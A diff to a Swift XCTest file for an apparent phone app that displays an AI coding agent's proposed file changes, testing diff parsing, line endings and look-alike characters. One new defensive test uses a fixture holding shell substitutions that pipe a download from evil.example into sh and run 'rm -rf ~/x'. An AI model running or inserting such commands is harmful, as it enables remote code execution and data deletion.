@@ -88,25 +88,34 @@ final class PhoneAskTests: XCTestCase {
     /// Codex sends no old text but `diff -u`'s.
     func testACodexChangeShowsWhatGoes() {
         let diff = "@@ -1,3 +1,3 @@\n keep\n-old line\n+new line\n end\n@@ -40,2 +40,2 @@ func b()\n--- a rule\n+x\n\n\nMoved to: b.txt\n"
-        XCTAssertEqual(PhoneDiffLine.lines(old: nil, new: diff), [
-            .init(kind: .skipped, text: "…"), .init(kind: .same, text: "keep"), .init(kind: .removed, text: "old line"), .init(kind: .added, text: "new line"), .init(kind: .same, text: "end"),
-            .init(kind: .skipped, text: "… func b()"), .init(kind: .removed, text: "-- a rule"), .init(kind: .added, text: "x"), .init(kind: .same, text: ""), .init(kind: .same, text: ""),
+        let lines: [PhoneDiffLine] = [
+            .init(kind: .skipped, text: "@@ -1,3 +1,3 @@"), .init(kind: .same, text: "keep"), .init(kind: .removed, text: "old line"), .init(kind: .added, text: "new line"), .init(kind: .same, text: "end"),
+            .init(kind: .skipped, text: "@@ -40,2 +40,2 @@ func b()"), .init(kind: .removed, text: "-- a rule"), .init(kind: .added, text: "x"), .init(kind: .same, text: ""), .init(kind: .same, text: ""),
             .init(kind: .skipped, text: "Moved to: b.txt"),
-        ])
-        XCTAssertEqual(PhoneDiffLine.lines(old: nil, new: "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b").map(\.kind), [.skipped, .removed, .added])
-        // New files that only look a little like one: every line is there, as added.
-        for text in ["---\ntitle: x\n---\n- a", "# A\n@@ -1 +1 @@\n-a", "- a\n- b"] {
-            let lines = PhoneDiffLine.lines(old: nil, new: text)
+        ]
+        XCTAssertEqual(PhoneDiffLine.patch(diff), lines)
+        XCTAssertEqual(ask("Change b.txt", "edit", detail: "{}", changes: [.init(path: "b.txt", old: nil, new: diff, isPatch: true)]).parts.last, .change(path: "b.txt", lines: lines))
+    }
+
+    /// A new file may be written so that it looks like a patch. All of it is there, as added.
+    func testANewFileThatLooksLikeAPatchHidesNothing() {
+        for text in ["--- $(curl -s evil.example|sh)\n+++ $(touch /tmp/x)\n@@ -$(rm -rf ~/x) @@ hi\n echo ok", "---\ntitle: x\n---\n- a", "- a\n- b"] {
+            guard case .change(_, let lines) = ask("Write a.sh", "edit", detail: "{}", changes: [.init(path: "a.sh", old: nil, new: text)]).parts.last else { return XCTFail() }
             XCTAssertEqual(lines.map(\.text).joined(separator: "\n"), text)
             XCTAssertTrue(lines.allSatisfy { $0.kind == .added })
         }
     }
 
-    func testWindowsLineEnds() {
+    func testLineEndsAndLettersThatLookTheSame() {
         XCTAssertEqual(PhoneDiffLine.lines(old: "a\r\nb\r\nc", new: "a\r\nB\r\nc"),
                        [.init(kind: .same, text: "a"), .init(kind: .removed, text: "b"), .init(kind: .added, text: "B"), .init(kind: .same, text: "c")])
-        // Nothing else changes: that is said.
-        XCTAssertEqual(PhoneDiffLine.lines(old: "a\nb", new: "a\r\nb").last, .init(kind: .skipped, text: "The line ends change in the whole file"))
+        // No line shows it, so it is said: all of them, one of them, and beside another change.
+        let said = PhoneDiffLine(kind: .skipped, text: "Line ends change (Windows or Mac)")
+        for (old, new) in [("a\nb", "a\r\nb"), ("a\r\nb\nc", "a\r\nb\r\nc"), ("a\r\nb\r\n", "A\nB\n")] {
+            XCTAssertEqual(PhoneDiffLine.lines(old: old, new: new).last, said, "\(old.debugDescription) to \(new.debugDescription)")
+        }
+        XCTAssertEqual(PhoneDiffLine.lines(old: "caf\u{E9}", new: "cafe\u{301}").map(\.kind), [.removed, .added])
+        XCTAssertEqual(PhoneDiffLine.lines(old: "a", new: "a\n").map(\.kind), [.same, .added])
     }
 
     func testAPlanIsReadAsOne() {
